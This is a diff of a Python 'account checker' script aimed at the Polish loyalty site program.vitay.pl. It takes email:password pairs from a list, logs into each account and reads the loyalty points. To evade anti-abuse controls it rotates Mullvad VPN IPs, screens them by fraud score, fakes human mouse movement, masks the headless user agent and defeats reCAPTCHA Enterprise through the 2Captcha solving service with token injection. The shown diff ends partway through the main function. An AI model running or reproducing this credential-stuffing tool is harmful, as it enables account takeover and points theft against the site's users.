@@ -7,39 +7,52 @@ from pathlib import Path
 from typing import List, Optional, Tuple
 from urllib.parse import urlparse, parse_qs
 
+import requests
 from dotenv import load_dotenv
 from patchright.sync_api import sync_playwright, Browser, BrowserContext, Page, Response
 from twocaptcha import TwoCaptcha
-from rich.progress import Progress, SpinnerColumn, BarColumn, TextColumn, TimeElapsedColumn
-
-try:
-    from pypasser.captcha import recaptcha as pypasser_recaptcha
-    from pypasser.exceptions import IpBlock
-    PYPASSER_AVAILABLE = True
-except ImportError:
-    PYPASSER_AVAILABLE = False
-    IpBlock = Exception
 
 load_dotenv()
 
 TWOCAPTCHA_API_KEY = os.getenv("2CAPTCHA_KEY", "")
+IPQS_API_KEY = os.getenv("IPQS_KEY", "")
 
 LOGIN_URL = "https://program.vitay.pl/logowanie.html"
+HOME_URL = "https://program.vitay.pl/"
 POINTS_URL = "https://program.vitay.pl/moje-konto.html"
 
-INPUT_EMAIL_SELECTOR = "#tbLogin"
-INPUT_PASSWORD_SELECTOR = "#tbPassword"
-SUBMIT_BUTTON_SELECTOR = 'input[type="submit"][value="Zaloguj"]'
-ERROR_MESSAGE_SELECTOR = "#ctl00_ctl00_cphMain_cphMain_divErrorMessage"
-POINTS_TOPBAR_SELECTOR = "#spanUserPoints"
-POINTS_BIG_SELECTOR = "div.points"
+INPUT_EMAIL = "#tbLogin"
+INPUT_PASSWORD = "#tbPassword"
+SUBMIT_BUTTON = 'input[type="submit"][value="Zaloguj"]'
+ERROR_MESSAGE = "#ctl00_ctl00_cphMain_cphMain_divErrorMessage"
+POINTS_TOPBAR = "#spanUserPoints"
+POINTS_BIG = "div.points"
 
 HEADLESS = True
-SLOW_MO_MS = 50
-VIEWPORT_WIDTH = 1920
-VIEWPORT_HEIGHT = 1400
+SLOW_MO = 30
+VIEWPORT = {"width": 1920, "height": 1400}
 
-KILL_COOKIE_BANNER_SCRIPT = """
+MAX_ATTEMPTS = 3
+MAX_IP_TRIES = 3
+TOKEN_WAIT_MS = 4000
+TOKEN_POLL_MS = 250
+
+COUNTRY_SCORES = {
+    "fi": 0.85, "nl": 0.85,
+    "pl": 0.50, "de": 0.50, "cz": 0.50, "sk": 0.50,
+    "ch": 0.50, "at": 0.50, "se": 0.50, "dk": 0.50,
+    "be": 0.35, "fr": 0.35, "it": 0.35, "es": 0.35, "gb": 0.35,
+    "ie": 0.30, "pt": 0.30, "ro": 0.30, "hu": 0.30, "lv": 0.30,
+    "ee": 0.30, "bg": 0.30, "gr": 0.30, "hr": 0.30, "si": 0.30, "rs": 0.30,
+}
+EUROPEAN_LOCATIONS = list(COUNTRY_SCORES.keys())
+PRIORITY_COUNTRIES = {"fi", "nl", "pl"}
+COUNTRY_STATS = {c: {"ok": 0, "try": 0} for c in EUROPEAN_LOCATIONS}
+
+_last_location: Optional[str] = None
+_last_ip: Optional[str] = None
+
+KILL_COOKIE_SCRIPT = """
 (() => {
     try {
         document.cookie = "CookieConsent={stamp:'abc123',necessary:true,preferences:true,statistics:true,marketing:true,method:'implied',ver:1,utc:1700000000,region:'pl'};path=/;domain=.vitay.pl;max-age=31536000";
@@ -53,82 +66,144 @@ KILL_COOKIE_BANNER_SCRIPT = """
             try { el.remove(); } catch(e) {}
         });
     };
-    const start = () => {
-        kill();
-        new MutationObserver(kill).observe(document.documentElement, {childList: true, subtree: true});
-        setInterval(kill, 200);
-    };
-    if (document.readyState === 'loading') document.addEventListener('DOMContentLoaded', start);
-    else start();
+    const start = () => { kill(); new MutationObserver(kill).observe(document.documentElement, {childList: true, subtree: true}); setInterval(kill, 200); };
+    document.readyState === 'loading' ? document.addEventListener('DOMContentLoaded', start) : start();
 })();
 """
 
-EUROPEAN_LOCATIONS = [
-    "pl", "de", "cz", "sk", "at", "hu", "lv", "ee",
-    "nl", "be", "fr", "dk", "se", "fi", "no", "ch", "it",
-    "es", "pt", "ie", "gb", "ro", "bg", "gr", "hr", "si", "rs",
-]
 
-_last_location: Optional[str] = None
-
-
-def run_mullvad_command(args: List[str], timeout: int = 30) -> Tuple[bool, str]:
+def run_mullvad(args: List[str], timeout: int = 20) -> Tuple[bool, str]:
     try:
-        result = subprocess.run(["mullvad"] + args, capture_output=True, text=True, timeout=timeout, shell=False)
-        return result.returncode == 0, ((result.stdout or "") + (result.stderr or "")).strip()
+        r = subprocess.run(["mullvad"] + args, capture_output=True, text=True, timeout=timeout)
+        return r.returncode == 0, ((r.stdout or "") + (r.stderr or "")).strip()
     except Exception as e:
         return False, str(e)
 
 
-def login_mullvad_account(account_number: str) -> bool:
-    print(f"[INFO] Logowanie do konta Mullvad: {account_number[:4]}...")
-    ok, out = run_mullvad_command(["account", "login", account_number])
+def login_mullvad(account: str) -> bool:
+    ok, out = run_mullvad(["account", "login", account])
     if not ok:
-        ok2, info = run_mullvad_command(["account", "get"])
-        if ok2 and account_number in info:
-            print("[INFO] Konto Mullvad już zalogowane.")
+        ok2, info = run_mullvad(["account", "get"])
+        if ok2 and account in info:
+            print("[INFO] Mullvad: już zalogowany")
             return True
-        print(f"[ERROR] Logowanie Mullvad: {out}")
+        print(f"[ERROR] Mullvad: {out[:100]}")
         return False
-    print("[INFO] Zalogowano do Mullvad.")
+    print("[INFO] Mullvad: zalogowany")
     return True
 
 
-def _pick_country() -> str:
-    global _last_location
-    choices = [c for c in EUROPEAN_LOCATIONS if c != _last_location] or EUROPEAN_LOCATIONS
-    return random.choice(choices)
+def fetch_mullvad_info() -> Optional[dict]:
+    try:
+        r = requests.get("https://am.i.mullvad.net/json", timeout=8)
+        if r.status_code == 200:
+            return r.json()
+    except Exception:
+        pass
+    return None
 
 
-def switch_mullvad_server() -> bool:
-    global _last_location
-    loc = _pick_country()
-    print(f"[INFO] Przełączanie VPN na: {loc}...")
-    ok, out = run_mullvad_command(["relay", "set", "location", loc])
+def fetch_ipqs(ip: str) -> Optional[dict]:
+    if not IPQS_API_KEY:
+        return None
+    try:
+        url = f"https://ipqualityscore.com/api/json/ip/{IPQS_API_KEY}/{ip}"
+        r = requests.get(url, params={"strictness": 1, "fast": 1}, timeout=8)
+        if r.status_code == 200:
+            return r.json()
+    except Exception:
+        pass
+    return None
+
+
+def classify_ip(data: Optional[dict]) -> Tuple[bool, str]:
+    if not data:
+        return True, "no-ipqs"
+    if data.get("recent_abuse") is True:
+        return False, f"abuse={data.get('fraud_score', '?')}"
+    if data.get("bot_status") is True:
+        return False, f"bot={data.get('fraud_score', '?')}"
+    fs = data.get("fraud_score", 0) or 0
+    if fs >= 75:
+        return False, f"score={fs}"
+    return True, f"score={fs}"
+
+
+def should_check_ipqs(country: Optional[str]) -> bool:
+    if not IPQS_API_KEY:
+        return False
+    return (country or "").lower() not in PRIORITY_COUNTRIES
+
+
+def pick_country(exclude: Optional[str] = None) -> str:
+    last = exclude or _last_location
+    priority_pool = [
+        c for c in PRIORITY_COUNTRIES
+        if COUNTRY_SCORES.get(c, 0) >= 0.5 and c != last
+    ]
+    if priority_pool and random.random() < 0.70:
+        return random.choice(priority_pool)
+
+    pool = [c for c in EUROPEAN_LOCATIONS if c != last]
+    if not pool:
+        pool = EUROPEAN_LOCATIONS
+    weights = [COUNTRY_SCORES.get(c, 0.1) for c in pool]
+    return random.choices(pool, weights=weights, k=1)[0]
+
+
+def switch_vpn() -> Tuple[bool, Optional[str], Optional[str]]:
+    global _last_location, _last_ip
+
+    loc = pick_country()
+    before_ip = _last_ip
+
+    ok, _ = run_mullvad(["relay", "set", "location", loc])
+    if not ok and loc != "pl":
+        ok, _ = run_mullvad(["relay", "set", "location", "pl"])
+        if ok:
+            loc = "pl"
     if not ok:
-        print(f"[ERROR] Nie udało się ustawić {loc}: {out}")
-        if loc == "pl":
-            return False
-        ok, out = run_mullvad_command(["relay", "set", "location", "pl"])
-        if not ok:
-            print(f"[ERROR] Fallback też zawiódł: {out}")
-            return False
-        loc = "pl"
-    ok, out = run_mullvad_command(["connect"])
-    if not ok:
-        ok2, status = run_mullvad_command(["status"])
-        if not (ok2 and "Connected" in status):
-            print(f"[ERROR] Połączenie: {out}")
-            return False
-    print("[INFO] Czekam na stabilizację VPN...")
-    time.sleep(6)
-    ok, status = run_mullvad_command(["status"])
-    _last_location = loc
-    if ok and "Connected" in status:
-        print(f"[INFO] VPN aktywny ({loc}).")
-        return True
-    print(f"[WARN] Status VPN: {status}")
-    return True
+        return False, None, None
+
+    run_mullvad(["disconnect"])
+    time.sleep(0.8)
+    run_mullvad(["connect"])
+
+    connected = False
+    for _ in range(20):
+        time.sleep(0.4)
+        ok, status = run_mullvad(["status"])
+        if ok and "Connected" in status:
+            connected = True
+            break
+
+    if not connected:
+        return False, None, None
+
+    for _ in range(4):
+        info = fetch_mullvad_info()
+        if info and info.get("mullvad_exit_ip"):
+            after_ip = info.get("ip")
+            country = info.get("country", "?")
+            if not before_ip or after_ip != before_ip:
+                _last_location = loc
+                _last_ip = after_ip
+                return True, after_ip, country
+        time.sleep(0.6)
+
+    return False, None, None
+
+
+def bump_country_score(country: Optional[str], delta: float):
+    if country and country in COUNTRY_SCORES:
+        COUNTRY_SCORES[country] = max(0.0, min(1.0, COUNTRY_SCORES[country] + delta))
+
+
+def bump_country_stat(country: Optional[str], ok: bool):
+    if country and country in COUNTRY_STATS:
+        COUNTRY_STATS[country]["try"] += 1
+        if ok:
+            COUNTRY_STATS[country]["ok"] += 1
 
 
 def find_bframe(page: Page):
@@ -138,72 +213,35 @@ def find_bframe(page: Page):
     return None
 
 
-def manually_click_audio_button(page: Page) -> bool:
-    frame = find_bframe(page)
-    if not frame:
-        return False
+def wait_for_captcha(page: Page) -> bool:
     try:
-        btn = frame.locator("#recaptcha-audio-button")
-        if btn.count() == 0:
-            print("[DEBUG] bframe bez #recaptcha-audio-button.")
-            return False
-        btn.click(force=True, timeout=5000)
-        print("[DEBUG] Ręcznie kliknięto #recaptcha-audio-button.")
+        page.wait_for_selector(".g-recaptcha iframe", state="visible", timeout=15000)
+        page.wait_for_timeout(700)
         return True
-    except Exception as e:
-        print(f"[WARN] manual audio click: {type(e).__name__}: {e}")
-        return False
-
-
-def audio_challenge_is_open(page: Page) -> bool:
-    frame = find_bframe(page)
-    if not frame:
-        return False
-    try:
-        return frame.locator("#audio-source").count() > 0 or frame.locator("#audio-response").count() > 0
     except Exception:
         return False
 
 
-def challenge_is_visible(page: Page) -> bool:
-    return find_bframe(page) is not None
-
-
-def wait_for_captcha_ready(page: Page) -> bool:
-    try:
-        page.wait_for_selector(".g-recaptcha", timeout=15000)
-        page.wait_for_timeout(2500)
-        page.wait_for_selector(".g-recaptcha iframe", state="visible", timeout=10000)
-        print("[DEBUG] Captcha gotowa.")
-        return True
-    except Exception as e:
-        print(f"[WARN] wait_for_captcha_ready: {type(e).__name__}: {e}")
-        return False
-
-
-def human_move_and_hover(page: Page, target_x: float, target_y: float):
-    start_x = random.randint(100, 1200)
-    start_y = random.randint(100, 700)
-    page.mouse.move(start_x, start_y)
-    time.sleep(random.uniform(0.2, 0.4))
-
-    overshoot_x = target_x + random.uniform(-25, 25) * random.choice([-1, 1])
-    overshoot_y = target_y + random.uniform(-12, 12) * random.choice([-1, 1])
-
-    steps = random.randint(20, 32)
+def human_move_and_hover(page: Page, tx: float, ty: float):
+    sx, sy = random.randint(100, 1200), random.randint(100, 700)
+    page.mouse.move(sx, sy)
+    time.sleep(random.uniform(0.15, 0.3))
+    ox = tx + random.uniform(-25, 25) * random.choice([-1, 1])
+    oy = ty + random.uniform(-12, 12) * random.choice([-1, 1])
+    steps = random.randint(18, 28)
     for i in range(steps):
         t = i / steps
         ease = t * t * (3 - 2 * t)
-        x = start_x + (overshoot_x - start_x) * ease + random.uniform(-5, 5)
-        y = start_y + (overshoot_y - start_y) * ease + random.uniform(-3, 3)
-        page.mouse.move(x, y)
-        time.sleep(random.uniform(0.008, 0.02))
+        page.mouse.move(
+            sx + (ox - sx) * ease + random.uniform(-5, 5),
+            sy + (oy - sy) * ease + random.uniform(-3, 3),
+        )
+        time.sleep(random.uniform(0.006, 0.015))
+    page.mouse.move(tx + random.uniform(-2, 2), ty + random.uniform(-2, 2))
+    time.sleep(random.uniform(0.3, 0.6))
 
-    page.mouse.move(target_x + random.uniform(-2, 2), target_y + random.uniform(-2, 2))
-    time.sleep(random.uniform(0.4, 0.8))
 
-
-def human_click_checkbox(page: Page) -> bool:
+def click_checkbox(page: Page) -> bool:
     try:
         iframe = page.locator(".g-recaptcha iframe").first
         if iframe.count() == 0:
@@ -211,110 +249,95 @@ def human_click_checkbox(page: Page) -> bool:
         box = iframe.bounding_box()
         if not box:
             return False
-        target_x = box["x"] + 28
-        target_y = box["y"] + 28
-        human_move_and_hover(page, target_x, target_y)
-        page.mouse.click(target_x + random.uniform(-1, 1), target_y + random.uniform(-1, 1))
-        print("[DEBUG] Kliknięto checkbox.")
+        tx, ty = box["x"] + 28, box["y"] + 28
+        human_move_and_hover(page, tx, ty)
+        page.mouse.click(tx + random.uniform(-1, 1), ty + random.uniform(-1, 1))
         return True
-    except Exception as e:
-        print(f"[WARN] human_click_checkbox: {type(e).__name__}: {e}")
+    except Exception:
         return False
 
 
-def get_current_response(page: Page) -> str:
+def get_response(page: Page) -> str:
     try:
-        resp = page.evaluate(
+        return page.evaluate(
             """() => {
                 try {
-                    if (window.grecaptcha && window.grecaptcha.enterprise && window.grecaptcha.enterprise.getResponse)
-                        return window.grecaptcha.enterprise.getResponse() || '';
-                    if (window.grecaptcha && window.grecaptcha.getResponse)
-                        return window.grecaptcha.getResponse() || '';
-                } catch (e) {}
-                const f = document.getElementById('g-recaptcha-response');
-                return f ? f.value : '';
+                    if (window.grecaptcha?.enterprise?.getResponse) return window.grecaptcha.enterprise.getResponse() || '';
+                    if (window.grecaptcha?.getResponse) return window.grecaptcha.getResponse() || '';
+                } catch(e) {}
+                return document.getElementById('g-recaptcha-response')?.value || '';
             }""",
             isolated_context=False,
-        )
-        return resp or ""
+        ) or ""
     except Exception:
         return ""
 
 
-def solve_with_pypasser_audio(page: Page) -> Optional[str]:
-    if not PYPASSER_AVAILABLE:
-        return None
-    try:
-        print("[INFO] PyPasser: audio...")
-        result = pypasser_recaptcha.v2.solve(page, attempts=2, timeout=30)
-        if result and result.is_solved and result.response_token and len(result.response_token) > 100:
-            print(f"[INFO] PyPasser OK ({len(result.response_token)} znaków).")
-            return result.response_token
-        print("[WARN] PyPasser bez tokenu.")
-        return None
-    except IpBlock:
-        print("[WARN] PyPasser: IpBlock.")
-        return None
-    except Exception as e:
-        print(f"[WARN] PyPasser: {type(e).__name__}: {e}")
-        return None
+def wait_for_token(page: Page, timeout_ms: int = TOKEN_WAIT_MS, poll_ms: int = TOKEN_POLL_MS) -> str:
+    attempts = timeout_ms // poll_ms
+    start = time.time()
+    for _ in range(attempts):
+        tok = get_response(page)
+        if tok and len(tok) > 100:
+            elapsed = int((time.time() - start) * 1000)
+            print(f"[INFO]   checkbox → token {len(tok)}z ({elapsed}ms)")
+            return tok
+        page.wait_for_timeout(poll_ms)
+    print(f"[WARN]   checkbox → brak tokenu ({timeout_ms}ms)")
+    return ""
 
 
-def extract_s_from_iframe(page: Page) -> Optional[str]:
+def extract_s(page: Page) -> Optional[str]:
     for frame in page.frames:
         if "recaptcha/enterprise/anchor" in frame.url:
             qs = parse_qs(urlparse(frame.url).query)
-            s_values = qs.get("s")
-            if s_values:
-                return s_values[0]
+            if qs.get("s"):
+                return qs["s"][0]
     return None
 
 
-def solve_captcha_2captcha(page: Page) -> Optional[str]:
+def solve_2captcha(page: Page) -> Optional[str]:
     try:
         widget = page.locator(".g-recaptcha").first
         sitekey = widget.get_attribute("data-sitekey")
         action = widget.get_attribute("data-action") or "login"
         if not sitekey:
             return None
-        s_value = extract_s_from_iframe(page)
-        payload = {"s": s_value} if s_value else None
-        user_agent = page.evaluate("navigator.userAgent")
-        clean_ua = re.sub(r"HeadlessChrome?/[\d.]+", "Chrome/128.0.0.0", user_agent)
-        solver = TwoCaptcha(TWOCAPTCHA_API_KEY)
-        kwargs = dict(sitekey=sitekey, url=page.url, enterprise=1, action=action, userAgent=clean_ua, invisible=0)
-        if payload:
-            kwargs["enterprisePayload"] = payload
-        print("[INFO] 2Captcha: wysyłanie...")
-        result = solver.recaptcha(**kwargs)
+        ua = re.sub(r"HeadlessChrome?/[\d.]+", "Chrome/128.0.0.0", page.evaluate("navigator.userAgent"))
+        kwargs = dict(sitekey=sitekey, url=page.url, enterprise=1, action=action, userAgent=ua, invisible=0)
+        s = extract_s(page)
+        if s:
+            kwargs["enterprisePayload"] = {"s": s}
+        print("[INFO]   2Captcha → wysyłanie...")
+        t0 = time.time()
+        result = TwoCaptcha(TWOCAPTCHA_API_KEY).recaptcha(**kwargs)
         token = result.get("code")
         if token and len(token) > 100:
-            print(f"[INFO] 2Captcha OK ({len(token)} znaków).")
+            elapsed = int((time.time() - t0))
+            print(f"[INFO]   2Captcha → token {len(token)}z ({elapsed}s)")
             return token
-        print(f"[ERROR] 2Captcha: {result}")
+        print(f"[ERROR]  2Captcha: {result.get('error_text', result)}")
         return None
     except Exception as e:
-        print(f"[ERROR] 2Captcha: {type(e).__name__}: {e}")
+        print(f"[ERROR]  2Captcha: {type(e).__name__}: {str(e)[:100]}")
         return None
 
 
 def inject_token(page: Page, token: str):
     page.evaluate(
         """(token) => {
-            const field = document.getElementById('g-recaptcha-response');
-            if (field) {
-                field.style.display = 'block';
-                field.value = token;
-                field.dispatchEvent(new Event('input', {bubbles: true}));
-                field.dispatchEvent(new Event('change', {bubbles: true}));
+            const f = document.getElementById('g-recaptcha-response');
+            if (f) {
+                f.style.display = 'block';
+                f.value = token;
+                f.dispatchEvent(new Event('input', {bubbles: true}));
+                f.dispatchEvent(new Event('change', {bubbles: true}));
             }
-            const w = document.querySelector('.g-recaptcha');
-            const cb = w && w.getAttribute('data-callback');
+            const cb = document.querySelector('.g-recaptcha')?.getAttribute('data-callback');
             if (cb && typeof window[cb] === 'function') { try { window[cb](token); } catch(e) {} }
             try {
                 const cfg = window.___grecaptcha_cfg;
-                if (cfg && cfg.clients) for (const k in cfg.clients) {
+                if (cfg?.clients) for (const k in cfg.clients) {
                     const c = cfg.clients[k];
                     for (const cid in c) if (c[cid] && typeof c[cid].callback === 'function') {
                         try { c[cid].callback(token); } catch(e) {}
@@ -325,38 +348,36 @@ def inject_token(page: Page, token: str):
         token,
         isolated_context=False,
     )
-    print(f"[DEBUG] Token wstrzyknięty ({len(token)} znaków).")
 
 
 def read_points(page: Page) -> Optional[str]:
-    for sel in (POINTS_TOPBAR_SELECTOR, POINTS_BIG_SELECTOR):
+    for sel in (POINTS_TOPBAR, POINTS_BIG):
         try:
-            text = page.inner_text(sel, timeout=2000)
+            text = page.inner_text(sel, timeout=1500)
             cleaned = re.sub(r"\D", "", text)
             if cleaned:
-                print(f"[DEBUG] Punkty z {sel}: {cleaned}")
                 return cleaned
         except Exception:
             pass
     return None
 
 
-def login_and_get_points(browser: Browser, email: str, password: str) -> Tuple[str, Optional[str]]:
+def login_attempt(browser: Browser, email: str, password: str, allow_2captcha: bool, do_warmup: bool) -> Tuple[str, Optional[str], bool]:
     context: Optional[BrowserContext] = None
     page: Optional[Page] = None
-    login_post_status: Optional[int] = None
+    post_status: Optional[int] = None
 
     try:
         context = browser.new_context(
             ignore_https_errors=True,
-            viewport={"width": VIEWPORT_WIDTH, "height": VIEWPORT_HEIGHT},
+            viewport=VIEWPORT,
             user_agent=("Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
                         "AppleWebKit/537.36 (KHTML, like Gecko) "
                         "Chrome/128.0.0.0 Safari/537.36"),
             locale="pl-PL",
             timezone_id="Europe/Warsaw",
         )
-        context.add_init_script(KILL_COOKIE_BANNER_SCRIPT)
+        context.add_init_script(KILL_COOKIE_SCRIPT)
         try:
             context.add_cookies([{
                 "name": "CookieConsent",
@@ -370,103 +391,95 @@ def login_and_get_points(browser: Browser, email: str, password: str) -> Tuple[s
         page = context.new_page()
 
         def on_response(resp: Response):
-            nonlocal login_post_status
+            nonlocal post_status
             try:
                 if resp.request.method == "POST" and resp.url.startswith(LOGIN_URL):
-                    login_post_status = resp.status
+                    post_status = resp.status
             except Exception:
                 pass
 
         page.on("response", on_response)
 
-        try:
-            page.goto(LOGIN_URL, wait_until="domcontentloaded", timeout=60000)
-        except Exception as e:
-            return "ERROR", f"Timeout: {type(e).__name__}"
-
-        page.wait_for_timeout(1000)
-
-        for func in ("WebForm_DoPostBackWithOptions", "Page_ClientValidate"):
+        if do_warmup:
             try:
-                page.wait_for_function(f"typeof {func} === 'function'", timeout=15000)
-            except Exception:
-                print(f"[WARN] Timeout {func}.")
-        try:
-            page.wait_for_function("typeof grecaptcha !== 'undefined'", timeout=15000)
-        except Exception:
-            print("[WARN] Timeout grecaptcha.")
-
-        page.fill(INPUT_EMAIL_SELECTOR, email)
-        page.fill(INPUT_PASSWORD_SELECTOR, password)
-
-        if not wait_for_captcha_ready(page):
-            return "ERROR", "Captcha nie załadowała się"
-
-        page.evaluate("""() => {
-            const w = document.querySelector('.g-recaptcha');
-            if (w) w.scrollIntoView({behavior: 'instant', block: 'center'});
-        }""")
-        page.wait_for_timeout(300)
-
-        human_click_checkbox(page)
-        page.wait_for_timeout(3500)
-
-        widget_token = get_current_response(page)
-        challenge = challenge_is_visible(page)
-        print(f"[DEBUG] getResponse={len(widget_token)} znaków, wyzwanie={challenge}")
-
-        if not (widget_token and len(widget_token) > 100 and not challenge):
-            if manually_click_audio_button(page):
-                page.wait_for_timeout(1500)
-                print(f"[DEBUG] Audio challenge otwarte: {audio_challenge_is_open(page)}")
-
-            token = solve_with_pypasser_audio(page)
-            if not token:
-                print("[INFO] Fallback 2Captcha.")
-                token = solve_captcha_2captcha(page)
-            if not token:
-                return "ERROR", "Nie udało się rozwiązać wyzwania"
-            inject_token(page, token)
-
-        page.wait_for_timeout(500)
-        final_token = get_current_response(page)
-        print(f"[DEBUG] Token przed submit: {len(final_token)} znaków.")
-        if len(final_token) < 100:
-            return "ERROR", "Brak tokenu przed submit"
-
-        try:
-            with page.expect_navigation(timeout=30000):
-                page.click(SUBMIT_BUTTON_SELECTOR)
-        except Exception as e:
-            print(f"[WARN] Brak nawigacji: {e}")
-
-        page.wait_for_timeout(2000)
-        print(f"[DEBUG] POST status={login_post_status}, URL={page.url}")
-
-        for sel in (ERROR_MESSAGE_SELECTOR, "#captchaError"):
-            try:
-                txt = page.inner_text(sel, timeout=500)
-                if txt and txt.strip():
-                    print(f"[DEBUG] '{sel}' = '{txt.strip()[:150]}'")
+                page.goto(HOME_URL, wait_until="domcontentloaded", timeout=15000)
+                page.wait_for_timeout(random.randint(700, 1300))
             except Exception:
                 pass
 
-        points = read_points(page)
-        if points is not None:
-            return "SUCCESS", points
+        try:
+            page.goto(LOGIN_URL, wait_until="domcontentloaded", timeout=45000)
+        except Exception as e:
+            return "ERROR", f"goto: {type(e).__name__}", True
+
+        page.wait_for_timeout(400)
+
+        for func in ("Page_ClientValidate", "grecaptcha"):
+            try:
+                page.wait_for_function(f"typeof {func} !== 'undefined'", timeout=8000)
+            except Exception:
+                pass
+
+        page.fill(INPUT_EMAIL, email)
+        page.fill(INPUT_PASSWORD, password)
+
+        if not wait_for_captcha(page):
+            return "ERROR", "captcha nie załadowała się", True
+
+        page.evaluate("() => document.querySelector('.g-recaptcha')?.scrollIntoView({behavior: 'instant', block: 'center'})")
+        page.wait_for_timeout(200)
+
+        click_checkbox(page)
+        token = wait_for_token(page)
+
+        if not token:
+            if not allow_2captcha:
+                return "RETRY", "checkbox bez tokenu", True
+            token = solve_2captcha(page)
+            if not token:
+                return "ERROR", "2Captcha nie zwróciła tokenu", False
+            inject_token(page, token)
+            page.wait_for_timeout(300)
+
+        final = get_response(page)
+        if len(final) < 100:
+            return "ERROR", "brak tokenu przed submit", False
+
+        try:
+            with page.expect_navigation(timeout=20000):
+                page.click(SUBMIT_BUTTON)
+        except Exception:
+            pass
+
+        page.wait_for_timeout(1200)
+
+        if post_status:
+            print(f"[INFO]   POST {post_status} → {page.url.replace('https://', '')[:40]}")
+
+        for sel in (ERROR_MESSAGE, "#captchaError"):
+            try:
+                txt = page.inner_text(sel, timeout=400)
+                if txt and txt.strip():
+                    print(f"[WARN]   {txt.strip()[:80]}")
+            except Exception:
+                pass
+
+        pts = read_points(page)
+        if pts is not None:
+            return "SUCCESS", pts, False
 
         if "logowanie.html" not in page.url:
             try:
-                page.goto(POINTS_URL, wait_until="domcontentloaded", timeout=60000)
-                page.wait_for_timeout(1000)
-                return "SUCCESS", (read_points(page) or "N/A")
+                page.goto(POINTS_URL, wait_until="domcontentloaded", timeout=45000)
+                page.wait_for_timeout(800)
+                return "SUCCESS", (read_points(page) or "N/A"), False
             except Exception:
-                return "SUCCESS", "N/A"
+                return "SUCCESS", "N/A", False
 
-        return "FAIL", f"Pozostał na logowaniu (POST status={login_post_status})"
+        return "FAIL", f"pozostał na logowaniu (POST={post_status})", False
 
     except Exception as e:
-        return "ERROR", f"{type(e).__name__}: {str(e)[:300]}"
+        return "ERROR", f"{type(e).__name__}: {str(e)[:200]}", True
     finally:
         if context:
             try:
@@ -475,79 +488,160 @@ def login_and_get_points(browser: Browser, email: str, password: str) -> Tuple[s
                 pass
 
 
+def login_with_retry(browser: Browser, email: str, password: str) -> Tuple[str, Optional[str], int]:
+    last: Tuple[str, Optional[str]] = ("ERROR", "brak prób")
+    current_country: Optional[str] = None
+
+    for attempt in range(1, MAX_ATTEMPTS + 1):
+        print(f"[INFO] Próba {attempt}/{MAX_ATTEMPTS}")
+
+        ip_ok = False
+        for ip_try in range(MAX_IP_TRIES):
+            vpn_ok, ip, country = switch_vpn()
+            if not vpn_ok or not ip:
+                continue
+            current_country = _last_location
+
+            if should_check_ipqs(country):
+                data = fetch_ipqs(ip)
+                ok, reason = classify_ip(data)
+            else:
+                ok, reason = True, "trusted"
+
+            marker = "✓" if ok else "✗"
+            print(f"[INFO]   VPN → {country} | {ip} | {reason} {marker}")
+
+            if ok:
+                ip_ok = True
+                break
+            bump_country_score(current_country, -0.15)
+
+        if not ip_ok:
+            last = ("ERROR", "nie znaleziono czystego IP")
+            break
+
+        allow_2captcha = (attempt == MAX_ATTEMPTS)
+        do_warmup = (attempt == 1)
+
+        status, detail, retry = login_attempt(browser, email, password, allow_2captcha, do_warmup)
+
+        if status == "SUCCESS":
+            bump_country_score(current_country, +0.05)
+            bump_country_stat(current_country, True)
+            return status, detail, attempt
+
+        last = (status, detail)
+        bump_country_stat(current_country, False)
+
+        if status == "RETRY":
+            print(f"[WARN]   {detail} → retry")
+            bump_country_score(current_country, -0.03)
+            continue
+
+        if status == "ERROR" and retry and attempt < MAX_ATTEMPTS:
+            print(f"[WARN]   {detail} → retry")
+            continue
+
+        if attempt == MAX_ATTEMPTS:
+            break
+
+    return last[0], last[1], MAX_ATTEMPTS
+
+
+def print_summary(results: List[Tuple[str, str, str, Optional[str], int, float]]):
+    succ = [r for r in results if r[2] == "SUCCESS"]
+    fail = [r for r in results if r[2] == "FAIL"]
+    err = [r for r in results if r[2] == "ERROR"]
+    total_tries = sum(r[4] for r in results)
+    avg_tries = total_tries / len(results) if results else 0
+    total_time = sum(r[5] for r in results)
+
+    print("\n" + "═" * 50)
+    print("PODSUMOWANIE")
+    print("═" * 50)
+    print(f"Konta:      {len(results)}")
+    print(f"SUCCESS:    {len(succ)}")
+    print(f"FAIL:       {len(fail)}")
+    print(f"ERROR:      {len(err)}")
+    print(f"Śr. prób:   {avg_tries:.1f}/konto")
+    print(f"Czas:       {total_time/60:.1f} min")
+    if succ:
+        total_pts = sum(int(r[3]) for r in succ if r[3] and r[3].isdigit())
+        print(f"Punkty:     {total_pts}")
+
+    print("\nRanking krajów:")
+    ranked = sorted(COUNTRY_SCORES.items(), key=lambda x: x[1], reverse=True)
+    for c, s in ranked[:10]:
+        st = COUNTRY_STATS[c]
+        marker = "★" if c in PRIORITY_COUNTRIES else " "
+        rate = (st["ok"] / st["try"] * 100) if st["try"] else 0
+        print(f" {marker} {c}: {s:.2f}  ({st['ok']}/{st['try']} = {rate:.0f}%)")
+
+
 def main():
-    print("=== VITAY CHECKER ===\n")
+    print("═" * 50)
+    print("VITAY CHECKER")
+    print("═" * 50 + "\n")
 
     if not TWOCAPTCHA_API_KEY:
-        print("[ERROR] Brak klucza 2Captcha. Ustaw 2CAPTCHA_KEY w pliku .env.")
+        print("[ERROR] Brak 2CAPTCHA_KEY w .env")
         return
+    if not IPQS_API_KEY:
+        print("[WARN] Brak IPQS_KEY – score IP pominięty (FI/NL i tak trusted)")
 
-    if not PYPASSER_AVAILABLE:
-        print("[WARN] PyPasser niedostępny – tylko 2Captcha.")
-
-    account_number = input("Numer konta Mullvad: ").strip()
-    if not account_number or not login_mullvad_account(account_number):
+    account = input("Numer konta Mullvad: ").strip()
+    if not account or not login_mullvad(account):
         return
 
     try:
-        lines = [l.strip() for l in Path("passy.txt").read_text(encoding="utf-8").splitlines() if l.strip()]
         accounts = []
-        for line in lines:
-            if ":" in line:
-                e, p = line.split(":", 1)
+        for line in Path("passy.txt").read_text(encoding="utf-8").splitlines():
+            if ":" in line.strip():
+                e, p = line.strip().split(":", 1)
                 accounts.append((e.strip(), p.strip()))
     except FileNotFoundError:
-        print("[ERROR] Brak passy.txt.")
+        print("[ERROR] Brak passy.txt")
         return
 
     if not accounts:
-        print("Brak kont.")
+        print("Brak kont")
         return
 
-    progress = Progress(
-        SpinnerColumn(),
-        TextColumn("[progress.description]{task.description}"),
-        BarColumn(),
-        TextColumn("[progress.percentage]{task.percentage:>3.0f}%"),
-        TimeElapsedColumn(),
-        transient=True,
-    )
-    task = progress.add_task("Sprawdzanie...", total=len(accounts))
-    results, errors = [], []
